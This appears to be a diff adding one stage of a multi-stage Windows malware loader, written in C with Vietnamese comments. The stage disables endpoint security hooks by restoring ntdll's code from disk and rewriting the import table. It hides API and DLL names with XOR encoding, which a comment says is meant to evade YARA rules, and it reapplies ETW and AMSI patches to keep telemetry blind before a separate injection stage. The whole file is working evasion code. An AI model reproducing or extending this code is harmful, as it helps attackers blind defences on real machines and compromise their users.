@@ -1,0 +1,330 @@
+// Slot 3: Unhooking Only (No Injection)
+// Combined unhooking from S12cybersecurity/NtUnhook (NTDLL unhooking) + Mr-Un1k0d3r/EDRs (IAT unhooking)
+// This slot only unhooks EDR hooks, no injection logic
+// Injection happens in Slot 4
+
+#include <winternl.h>
+#include <dbghelp.h>
+#include <psapi.h>
+#pragma comment (lib, "dbghelp.lib")
+
+// Khai báo typedef cho các hàm sẽ resolve động để giữ IAT sạch
+typedef UINT (WINAPI* pfnGetSystemDirectoryA)(LPSTR, UINT);
+typedef HANDLE (WINAPI* pfnCreateFileA)(LPCSTR, DWORD, DWORD, LPSECURITY_ATTRIBUTES, DWORD, DWORD, HANDLE);
+typedef HANDLE (WINAPI* pfnCreateFileMappingA)(HANDLE, LPSECURITY_ATTRIBUTES, DWORD, DWORD, DWORD, LPCSTR);
+typedef LPVOID (WINAPI* pfnMapViewOfFile)(HANDLE, DWORD, DWORD, DWORD, SIZE_T);
+typedef BOOL (WINAPI* pfnUnmapViewOfFile)(LPCVOID);
+typedef BOOL (WINAPI* pfnCloseHandle)(HANDLE);
+typedef HMODULE (WINAPI* pfnGetModuleHandleA)(LPCSTR);
+typedef HMODULE (WINAPI* pfnLoadLibraryA)(LPCSTR);
+typedef FARPROC (WINAPI* pfnGetProcAddress)(HMODULE, LPCSTR);
+typedef BOOL (WINAPI* pfnVirtualProtect)(LPVOID, SIZE_T, DWORD, PDWORD);
+typedef BOOL (WINAPI* pfnFlushInstructionCache)(HANDLE, LPCVOID, SIZE_T);
+
+#ifndef UNHOOK_NTDLL_FROM_DISK_DEFINED
+#define UNHOOK_NTDLL_FROM_DISK_DEFINED
+
+// Unhook NTDLL directly from disk (PerunsFart / SharpUnhooker pattern)
+BOOL unhook_ntdll_from_disk() {
+    // Resolve động toàn bộ API cần thiết (XOR key 0x5B)
+    const unsigned char enc_gsd[] = { 0x1c, 0x3e, 0x2f, 0x08, 0x22, 0x28, 0x2f, 0x3e, 0x36, 0x1f, 0x32, 0x29, 0x3e, 0x38, 0x2f, 0x34, 0x29, 0x22, 0x1a };
+    const unsigned char enc_cf[]  = { 0x18, 0x29, 0x3e, 0x3a, 0x2f, 0x3e, 0x1d, 0x32, 0x37, 0x3e, 0x1a };
+    const unsigned char enc_cfm[] = { 0x18, 0x29, 0x3e, 0x3a, 0x2f, 0x3e, 0x1d, 0x32, 0x37, 0x3e, 0x16, 0x3a, 0x2b, 0x2b, 0x32, 0x35, 0x3c, 0x1a }; // CreateFileMappingA
+    const unsigned char enc_mvf[] = { 0x16, 0x3a, 0x2b, 0x0d, 0x32, 0x3e, 0x2c, 0x14, 0x3d, 0x1d, 0x32, 0x37, 0x3e }; // MapViewOfFile
+    const unsigned char enc_umv[] = { 0x0e, 0x35, 0x36, 0x3a, 0x2b, 0x0d, 0x32, 0x3e, 0x2c, 0x14, 0x3d, 0x1d, 0x32, 0x37, 0x3e }; // UnmapViewOfFile
+    const unsigned char enc_ch[]  = { 0x18, 0x37, 0x34, 0x28, 0x3e, 0x13, 0x3a, 0x35, 0x3f, 0x37, 0x3e }; // CloseHandle
+    const unsigned char enc_gmh[] = { 0x1c, 0x3e, 0x2f, 0x16, 0x34, 0x3f, 0x2e, 0x37, 0x3e, 0x13, 0x3a, 0x35, 0x3f, 0x37, 0x3e, 0x1a }; // GetModuleHandleA
+    const unsigned char enc_vp[]  = { 0x0d, 0x32, 0x29, 0x2f, 0x2e, 0x3a, 0x37, 0x0b, 0x29, 0x34, 0x2f, 0x3e, 0x38, 0x2f };
+    const unsigned char enc_fic[] = { 0x1d, 0x37, 0x2e, 0x28, 0x33, 0x12, 0x35, 0x28, 0x2f, 0x29, 0x2e, 0x38, 0x2f, 0x32, 0x34, 0x35, 0x18, 0x3a, 0x38, 0x33, 0x3e };
+
+    pfnGetSystemDirectoryA fnGetSysDir = (pfnGetSystemDirectoryA)resolve_core_api(enc_gsd, sizeof(enc_gsd));
+    pfnCreateFileA fnCreateFile = (pfnCreateFileA)resolve_core_api(enc_cf, sizeof(enc_cf));
+    pfnCreateFileMappingA fnCreateMapping = (pfnCreateFileMappingA)resolve_core_api(enc_cfm, sizeof(enc_cfm));
+    pfnMapViewOfFile fnMapView = (pfnMapViewOfFile)resolve_core_api(enc_mvf, sizeof(enc_mvf));
+    pfnUnmapViewOfFile fnUnmapView = (pfnUnmapViewOfFile)resolve_core_api(enc_umv, sizeof(enc_umv));
+    pfnCloseHandle fnCloseHandle = (pfnCloseHandle)resolve_core_api(enc_ch, sizeof(enc_ch));
+    pfnGetModuleHandleA fnGetModuleHandle = (pfnGetModuleHandleA)resolve_core_api(enc_gmh, sizeof(enc_gmh));
+    pfnVirtualProtect fnVirtualProtect = (pfnVirtualProtect)resolve_core_api(enc_vp, sizeof(enc_vp));
+    pfnFlushInstructionCache fnFlush = (pfnFlushInstructionCache)resolve_core_api(enc_fic, sizeof(enc_fic));
+
+    if (!fnGetSysDir || !fnCreateFile || !fnCreateMapping || !fnMapView || !fnUnmapView || !fnCloseHandle || !fnGetModuleHandle || !fnVirtualProtect || !fnFlush) {
+        DBG("[DEBUG] Failed to resolve APIs for NTDLL unhooking\n");
+        return FALSE;
+    }
+
+    char ntdllPath[MAX_PATH];
+    if (!fnGetSysDir(ntdllPath, MAX_PATH - 16)) {
+        DBG("[GetSysDir_FAIL:%lu]\n", GetLastError());
+        return FALSE;
+    }
+    // "\\ntdll.dll" - Key 0x5B
+    const unsigned char enc_suffix[] = { 0x07, 0x35, 0x2f, 0x3f, 0x37, 0x37, 0x75, 0x3f, 0x37, 0x37 };
+    char s_suffix[16];
+    decode_str_simple(s_suffix, enc_suffix, sizeof(enc_suffix), 0x5B);
+    strcat(ntdllPath, s_suffix);
+
+    HANDLE hFile = fnCreateFile(ntdllPath, GENERIC_READ, FILE_SHARE_READ, NULL, OPEN_EXISTING, 0, NULL);
+    if (hFile == INVALID_HANDLE_VALUE) {
+        DBG("[DEBUG] Failed to open ntdll.dll from disk: %d\n", GetLastError());
+        return FALSE;
+    }
+
+    BOOL isImageMapping = TRUE;
+    HANDLE hMap = fnCreateMapping(hFile, NULL, PAGE_READONLY | SEC_IMAGE, 0, 0, NULL);
+    if (!hMap) {
+        isImageMapping = FALSE;
+        hMap = fnCreateMapping(hFile, NULL, PAGE_READONLY, 0, 0, NULL);
+    }
+    if (!hMap) {
+        DBG("[DEBUG] CreateFileMappingA failed: %d\n", GetLastError());
+        fnCloseHandle(hFile);
+        return FALSE;
+    }
+
+    PVOID pMap = fnMapView(hMap, FILE_MAP_READ, 0, 0, 0);
+    if (!pMap) {
+        DBG("[DEBUG] MapViewOfFile failed: %d\n", GetLastError());
+        fnCloseHandle(hMap);
+        fnCloseHandle(hFile);
+        return FALSE;
+    }
+
+    // >>> SỬA LẦN 1: Mã hóa chuỗi "ntdll.dll" (Key 0x5B) thay vì để plaintext
+    const unsigned char enc_ntdll[] = { 0x35, 0x2f, 0x3f, 0x37, 0x37, 0x75, 0x3f, 0x37, 0x37 };
+    char s_ntdll[16];
+    decode_str_simple(s_ntdll, enc_ntdll, sizeof(enc_ntdll), 0x5B);
+
+    HMODULE hNtdllLocal = fnGetModuleHandle(s_ntdll);
+    if (!hNtdllLocal) {
+        fnUnmapView(pMap);
+        fnCloseHandle(hMap);
+        fnCloseHandle(hFile);
+        return FALSE;
+    }
+
+    PIMAGE_DOS_HEADER dosDisk = (PIMAGE_DOS_HEADER)pMap;
+    if (dosDisk->e_magic != IMAGE_DOS_SIGNATURE) {
+        fnUnmapView(pMap);
+        fnCloseHandle(hMap);
+        fnCloseHandle(hFile);
+        return FALSE;
+    }
+
+    PIMAGE_NT_HEADERS ntDisk = (PIMAGE_NT_HEADERS)((BYTE*)pMap + dosDisk->e_lfanew);
+    BOOL success = FALSE;
+    for (WORD s = 0; s < ntDisk->FileHeader.NumberOfSections; s++) {
+        PIMAGE_SECTION_HEADER sec = (PIMAGE_SECTION_HEADER)((PBYTE)IMAGE_FIRST_SECTION(ntDisk) + (s * sizeof(IMAGE_SECTION_HEADER)));
+        if (memcmp(sec->Name, ".text", 5) == 0) {
+            LPVOID textBaseLocal = (BYTE*)hNtdllLocal + sec->VirtualAddress;
+            BYTE* cleanText = isImageMapping ? ((BYTE*)pMap + sec->VirtualAddress) : ((BYTE*)pMap + sec->PointerToRawData);
+            SIZE_T textSize = isImageMapping ? sec->Misc.VirtualSize : sec->SizeOfRawData;
+            SIZE_T protectSize = sec->Misc.VirtualSize;
+
+            DWORD oldProtect = 0;
+            if (fnVirtualProtect(textBaseLocal, protectSize, PAGE_EXECUTE_READWRITE, &oldProtect)) {
+                SIZE_T copySize = (textSize < protectSize) ? textSize : protectSize;
+                memcpy(textBaseLocal, cleanText, copySize);
+                if (!isImageMapping && protectSize > sec->SizeOfRawData) {
+                    memset((BYTE*)textBaseLocal + sec->SizeOfRawData, 0, protectSize - sec->SizeOfRawData);
+                }
+                fnVirtualProtect(textBaseLocal, protectSize, oldProtect, &oldProtect);
+                fnFlush(GetCurrentProcess(), textBaseLocal, protectSize);
+                DBG("[DEBUG] NTDLL .text unhooked cleanly from disk (%zu bytes, 0 process IOC)\n", textSize);
+                success = TRUE;
+            }
+            break;
+        }
+    }
+
+    fnUnmapView(pMap);
+    fnCloseHandle(hMap);
+    fnCloseHandle(hFile);
+    return success;
+}
+#endif
+
+// Unhook IAT (Mr-Un1k0d3r/EDRs pattern)
+BOOL unhook_iat() {
+    // Resolve động các API cần thiết cho IAT Unhooking
+    const unsigned char enc_vp[]  = { 0x0d, 0x32, 0x29, 0x2f, 0x2e, 0x3a, 0x37, 0x0b, 0x29, 0x34, 0x2f, 0x3e, 0x38, 0x2f };
+    const unsigned char enc_gmh[] = { 0x1c, 0x3e, 0x2f, 0x16, 0x34, 0x3f, 0x2e, 0x37, 0x3e, 0x13, 0x3a, 0x35, 0x3f, 0x37, 0x3e, 0x1a }; // GetModuleHandleA
+    const unsigned char enc_lla[] = { 0x17, 0x34, 0x3a, 0x3f, 0x17, 0x32, 0x39, 0x29, 0x3a, 0x29, 0x22, 0x1a }; // LoadLibraryA
+    const unsigned char enc_gpa[] = { 0x1c, 0x3e, 0x2f, 0x0b, 0x29, 0x34, 0x38, 0x1a, 0x3f, 0x3f, 0x29, 0x3e, 0x28, 0x28 };
+
+    pfnVirtualProtect fnVirtualProtect = (pfnVirtualProtect)resolve_core_api(enc_vp, sizeof(enc_vp));
+    pfnGetModuleHandleA fnGetModuleHandle = (pfnGetModuleHandleA)resolve_core_api(enc_gmh, sizeof(enc_gmh));
+    pfnLoadLibraryA fnLoadLibrary = (pfnLoadLibraryA)resolve_core_api(enc_lla, sizeof(enc_lla));
+    pfnGetProcAddress fnGetProcAddress = (pfnGetProcAddress)resolve_core_api(enc_gpa, sizeof(enc_gpa));
+
+    if (!fnVirtualProtect || !fnGetModuleHandle || !fnLoadLibrary || !fnGetProcAddress) return FALSE;
+
+    ULONG size;
+    DWORD i, j, x;
+    DWORD oldProtect = 0;
+    BOOL found = false;
+
+    HANDLE baseAddress = fnGetModuleHandle(NULL);
+    PIMAGE_IMPORT_DESCRIPTOR importTbl = (PIMAGE_IMPORT_DESCRIPTOR) ImageDirectoryEntryToDataEx(
+                                                baseAddress,
+                                                TRUE,
+                                                IMAGE_DIRECTORY_ENTRY_IMPORT,
+                                                &size,
+                                                NULL);
+
+    DWORD nbelement = size / 20;
+    for (i = 0; i < nbelement; i++) {
+        if (!importTbl[i].Name && !importTbl[i].FirstThunk) break;
+        char * importName = (char *)((PBYTE) baseAddress + importTbl[i].Name);
+        DBG("[DEBUG] Checking IAT for %s\n", importName);
+
+        if (importTbl[i].OriginalFirstThunk == 0) {
+            DBG("[DEBUG] Import %s has no OriginalFirstThunk (bound-only), skipping\n", importName);
+            continue;
+        }
+
+        PIMAGE_THUNK_DATA thunk = (PIMAGE_THUNK_DATA) ((PBYTE) baseAddress + importTbl[i].FirstThunk);
+        PIMAGE_THUNK_DATA originalFirstThunk = (PIMAGE_THUNK_DATA) ((PBYTE) baseAddress + importTbl[i].OriginalFirstThunk);
+        PIMAGE_IMPORT_BY_NAME function = NULL;
+        char* functionName;
+
+        const LPVOID BaseDLLAddr = (LPVOID)fnGetModuleHandle((LPCSTR)importName);
+        if (!BaseDLLAddr) {
+            continue;
+        }
+
+        PIMAGE_DOS_HEADER pImgDOSHead = (PIMAGE_DOS_HEADER) BaseDLLAddr;
+        PIMAGE_NT_HEADERS pImgNTHead = (PIMAGE_NT_HEADERS)((DWORD_PTR) BaseDLLAddr + pImgDOSHead->e_lfanew);
+        PIMAGE_EXPORT_DIRECTORY pImgExpDir =(PIMAGE_EXPORT_DIRECTORY)((LPBYTE)BaseDLLAddr+pImgNTHead->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].VirtualAddress);
+        PDWORD Address=(PDWORD)((LPBYTE)BaseDLLAddr+pImgExpDir->AddressOfFunctions);
+        PDWORD Name=(PDWORD)((LPBYTE)BaseDLLAddr+pImgExpDir->AddressOfNames);
+        PWORD Ordinal=(PWORD)((LPBYTE)BaseDLLAddr+pImgExpDir->AddressOfNameOrdinals);
+
+        while (originalFirstThunk->u1.AddressOfData != 0) {
+            if (IMAGE_SNAP_BY_ORDINAL(originalFirstThunk->u1.Ordinal)) {
+                ++originalFirstThunk;
+                ++thunk;
+                continue;
+            }
+            function = (PIMAGE_IMPORT_BY_NAME)((DWORD_PTR)baseAddress + originalFirstThunk->u1.AddressOfData);
+            functionName = function->Name;
+            int sizetab = 7;
+
+            // >>> SỬA LẦN 2: Mã hóa toàn bộ danh sách exclude (Key 0x5B) để tránh YARA rule
+            const unsigned char enc_ex1[] = { 0x1e, 0x35, 0x2f, 0x3e, 0x29, 0x18, 0x29, 0x32, 0x2f, 0x32, 0x38, 0x3a, 0x37, 0x08, 0x3e, 0x38, 0x2f, 0x32, 0x34, 0x35 };
+            const unsigned char enc_ex2[] = { 0x17, 0x3e, 0x3a, 0x2d, 0x3e, 0x18, 0x29, 0x32, 0x2f, 0x32, 0x38, 0x3a, 0x37, 0x08, 0x3e, 0x38, 0x2f, 0x32, 0x34, 0x35 };
+            const unsigned char enc_ex3[] = { 0x1f, 0x3e, 0x37, 0x3e, 0x2f, 0x3e, 0x18, 0x29, 0x32, 0x2f, 0x32, 0x38, 0x3a, 0x37, 0x08, 0x3e, 0x38, 0x2f, 0x32, 0x34, 0x35 };
+            const unsigned char enc_ex4[] = { 0x12, 0x35, 0x32, 0x2f, 0x32, 0x3a, 0x37, 0x32, 0x21, 0x3e, 0x08, 0x17, 0x32, 0x28, 0x2f, 0x13, 0x3e, 0x3a, 0x3f };
+            const unsigned char enc_ex5[] = { 0x13, 0x3e, 0x3a, 0x2b, 0x1a, 0x37, 0x37, 0x34, 0x38 };
+            const unsigned char enc_ex6[] = { 0x13, 0x3e, 0x3a, 0x2b, 0x09, 0x3e, 0x1a, 0x37, 0x37, 0x34, 0x38 };
+            const unsigned char enc_ex7[] = { 0x13, 0x3e, 0x3a, 0x2b, 0x08, 0x32, 0x21, 0x3e };
+
+            char s_ex1[32], s_ex2[32], s_ex3[32], s_ex4[32], s_ex5[16], s_ex6[16], s_ex7[16];
+            decode_str_simple(s_ex1, enc_ex1, sizeof(enc_ex1), 0x5B);
+            decode_str_simple(s_ex2, enc_ex2, sizeof(enc_ex2), 0x5B);
+            decode_str_simple(s_ex3, enc_ex3, sizeof(enc_ex3), 0x5B);
+            decode_str_simple(s_ex4, enc_ex4, sizeof(enc_ex4), 0x5B);
+            decode_str_simple(s_ex5, enc_ex5, sizeof(enc_ex5), 0x5B);
+            decode_str_simple(s_ex6, enc_ex6, sizeof(enc_ex6), 0x5B);
+            decode_str_simple(s_ex7, enc_ex7, sizeof(enc_ex7), 0x5B);
+
+            char* exclude[] = { s_ex1, s_ex2, s_ex3, s_ex4, s_ex5, s_ex6, s_ex7 };
+            for (x = 0; x < (DWORD)sizetab; x++){
+                if(_stricmp(functionName, exclude[x]) == 0){
+                    found = true;
+                }
+            }
+
+            if(!found) {
+                PROC realFnAddr = NULL;
+                DWORD exportDirRVA = pImgNTHead->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].VirtualAddress;
+                DWORD exportDirSize = pImgNTHead->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].Size;
+
+                for(j=0; j < pImgExpDir->NumberOfFunctions; j++){
+                    if(!strcmp(functionName, (char*)BaseDLLAddr + Name[j])){
+                        DWORD funcRVA = Address[Ordinal[j]];
+                        if (funcRVA >= exportDirRVA && funcRVA < exportDirRVA + exportDirSize) {
+                            const char* forwarderStr = (const char*)BaseDLLAddr + funcRVA;
+                            const char* dot = strchr(forwarderStr, '.');
+                            if (dot) {
+                                char targetDll[64] = {0};
+                                size_t dllLen = dot - forwarderStr;
+                                if (dllLen < sizeof(targetDll) - 5) {
+                                    memcpy(targetDll, forwarderStr, dllLen);
+                                    // ".dll" - Key 0x5B
+                                    const unsigned char enc_dll_suf[] = { 0x75, 0x3f, 0x37, 0x37 };
+                                    char s_dll_suf[8];
+                                    decode_str_simple(s_dll_suf, enc_dll_suf, sizeof(enc_dll_suf), 0x5B);
+                                    strcat(targetDll, s_dll_suf);
+                                    HMODULE hFwd = fnGetModuleHandle(targetDll);
+                                    if (!hFwd) {
+                                        hFwd = fnLoadLibrary(targetDll);
+                                    }
+                                    if (hFwd) {
+                                        realFnAddr = fnGetProcAddress(hFwd, dot + 1);
+                                    }
+                                }
+                            }
+                        } else {
+                            realFnAddr = (PROC)((uintptr_t)BaseDLLAddr + funcRVA);
+                        }
+                        break;
+                    }
+                }
+
+                if (realFnAddr == NULL) {
+                    ++originalFirstThunk;
+                    ++thunk;
+                    found = false;
+                    continue;
+                }
+
+                PROC * currentFuncAddr = (PROC *) &thunk->u1.Function;
+                if(*currentFuncAddr != realFnAddr) {
+                    oldProtect = 0;
+                    if (fnVirtualProtect((LPVOID) currentFuncAddr, sizeof(PROC), PAGE_READWRITE, &oldProtect)) {
+                        DBG("[DEBUG] Function %s is hooked - unhooking (restored to %p)\n", functionName, realFnAddr);
+                        *currentFuncAddr = realFnAddr;
+                        fnVirtualProtect((LPVOID) currentFuncAddr, sizeof(PROC), oldProtect, &oldProtect);
+                    }
+                }
+            }
+            ++originalFirstThunk;
+            ++thunk;
+            found = false;
+        }
+    }
+
+    DBG("[DEBUG] IAT unhooking completed\n");
+    return TRUE;
+}
+
+void run_stage_3(PayloadContext* ctx) {
+    DBG("[STAGE_3: Unhooking Only (No Injection)]\n");
+
+    // Unhooking là best-effort (soft-fail): fail không abort stage,
+    // Slot 4 sẽ fallback về API thường. Ghi flag riêng để evaluator biết.
+    ctx->ntdll_unhooked = unhook_ntdll_from_disk();
+    if (!ctx->ntdll_unhooked) {
+        DBG("[DEBUG] Failed to unhook NTDLL from disk - continuing anyway\n");
+    }
+
+    ctx->iat_unhooked = unhook_iat();
+    if (!ctx->iat_unhooked) {
+        DBG("[DEBUG] Failed to unhook IAT - continuing anyway\n");
+    }
+
+    // NTDLL .text was restored from disk -> any ETW patches applied in
+    // Slot 2 were wiped. Re-apply them so the combo keeps telemetry blind.
+    if (ctx->etw_patched) {
+        int reapplied = reapply_etw_patches();
+        DBG("[DEBUG] Re-applied %d ETW patch(es) after unhooking\n", reapplied);
+    }
+    if (ctx->amsi_patched) {
+        int reapplied = reapply_amsi_patch();
+        DBG("[DEBUG] Re-applied %d AMSI patch(es) after unhooking\n", reapplied);
+    }
+
+    DBG("[DEBUG] Unhooking stage finished (ntdll=%d, iat=%d)\n", ctx->ntdll_unhooked, ctx->iat_unhooked);
+    ctx->stage_3_ok = true;
+    // >>> SỬA LẦN 3: Đã xóa dòng DBG("[CHECKPOINT:STAGE_3_PASSED]\n"); vì main() đã in rồi
+}
